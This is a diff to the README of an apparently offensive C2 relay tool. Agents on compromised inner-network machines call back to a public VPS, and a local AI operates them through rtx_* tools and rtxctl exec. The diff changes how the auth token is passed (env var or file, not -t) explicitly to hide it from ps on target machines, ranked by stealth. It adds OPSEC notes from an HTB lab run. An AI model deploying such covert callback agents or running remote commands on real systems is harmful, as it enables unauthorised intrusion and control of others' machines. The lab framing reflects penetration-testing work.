@@ -53,13 +53,15 @@ CGO_ENABLED=0 GOOS=linux GOARCH=amd64 go build -ldflags="-s -w" -trimpath -o bin
 
 # 1. Start server on a public VPS (relay controller)
 #    :9000 accepts agent callbacks (public — open in cloud security group); control API binds 127.0.0.1 only
-./server -l :9000 -t <strong-random-token> --ctrl 127.0.0.1:9001
+RTX_TOKEN=<strong-random-token> ./server -l :9000 --ctrl 127.0.0.1:9001   # or -t (visible in ps) / -tf <file>
 
 # 2. Local tunnel to the control API
 ssh -N -f -L 9001:127.0.0.1:9001 root@<vps>
 
 # 3. Deploy agent on the inner-network machine (zero-dependency, upload and run; see bin/ for platforms)
-./agent-linux-amd64 -c <vps>:9000 -t <token> -i <unique-host-name> -q
+RTX_TOKEN=<token> ./agent-linux-amd64 -c <vps>:9000 -i <unique-host-name> -q
+#   token 三种传法（按隐蔽性排序）：RTX_TOKEN=<t>（推荐） > -tf <文件> > -t <t>（进 ps cmdline）
+#   目标机上任何用户都能读 /proc/<pid>/cmdline ⇒ 部署脚本别写 -t
 
 # TLS channel (v1.1, recommended when agents dial the public server directly):
 #   add -tls to server (auto-generates cert & prints pin fp); agent dials with -tls -pin <fp>
@@ -94,13 +96,13 @@ Local AI ─SSH tunnel─▶ VPS server ─▶ inner agent ─▶ target exec (c
 ```bash
 # 1) Run server on VPS (C2 relay) — open port 9000 in the cloud security group
 TOKEN=$(openssl rand -hex 16)
-./server-linux-amd64 -l :9000 -t "$TOKEN" --ctrl 127.0.0.1:9001   # add -tls to encrypt, -wsl :9080 for WS
+RTX_TOKEN="$TOKEN" ./server-linux-amd64 -l :9000 --ctrl 127.0.0.1:9001   # add -tls / -wsl; or -t / -tf
 # 2) Reach the control API from local
 ssh -N -f -L 9001:127.0.0.1:9001 root@<vps>
 # 3) Configure locally
 rtxctl init --ctrl http://127.0.0.1:9001 --token "$TOKEN"
 # 4) Deploy the agent on the inner-network target (single file, pick arch)
-./agent -c <vps>:9000 -t "$TOKEN" -i <name> -tls -pin <server-fp> -q
+RTX_TOKEN="$TOKEN" ./agent -c <vps>:9000 -i <name> -tls -pin <server-fp> -q   # or -tf /root/.rtx_token
 # 5) Operate from local (AI uses rtx_* tools / rtxctl against the inner machine)
 rtxctl ls && rtxctl exec -cmd "whoami"
 ```
@@ -135,7 +137,7 @@ Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|
 ### Operational OPSEC notes (empirically confirmed 2026-11, HTB Takeoff, local-machine-as-server)
 
 - ⚠️ **Binding ctrl to 0.0.0.0 lets a compromised target hit your C2**: target root can read the token from the agent's `ps` cmdline AND dial back to the ctrl port → can control/kill your agents or pivot through your C2 into your network. Always bind 127.0.0.1 (empirically: target `nc -z <your-VPN-IP> <ctrl-port>` = REACHABLE, `curl` returns 404).
-- **Use the `RTX_TOKEN` env var, not `-t`**: `-t` puts the token in the agent's `ps` command line (empirically visible in plaintext); systemd units should use `Environment=RTX_TOKEN=...` with no `-t` in ExecStart.
+- **Use the `RTX_TOKEN` env var (or `-tf <file>`), not `-t`**: `-t` puts the token in the agent's `ps` command line (empirically visible in plaintext); systemd units should use `Environment=RTX_TOKEN=...` with no `-t` in ExecStart. `-tf` reads the token from a file (trimmed), so nothing lands in the cmdline either. Verified 2026-11-09: with `RTX_TOKEN`, `/proc/<pid>/cmdline` contains **no** 32-hex token.
 - **Agent id must be unique per process**: the server registers by id, last writer wins; reusing an id makes the whole id appear offline after you kill any one process.
 - **When cleaning up the channel's own processes via that channel, use explicit PIDs**: a broad `-f` pattern (e.g. `pkill -f rtxa`) matches the agent itself → exec timeout (self-DoS).
 - **Verify reachability from the target side**: `nc <your-own-VPN/tun-IP>` from the server host can be a false negative (macOS doesn't loop back to its own tun IP); confirm from the agent side with `nc -z <server-IP> <port>`.
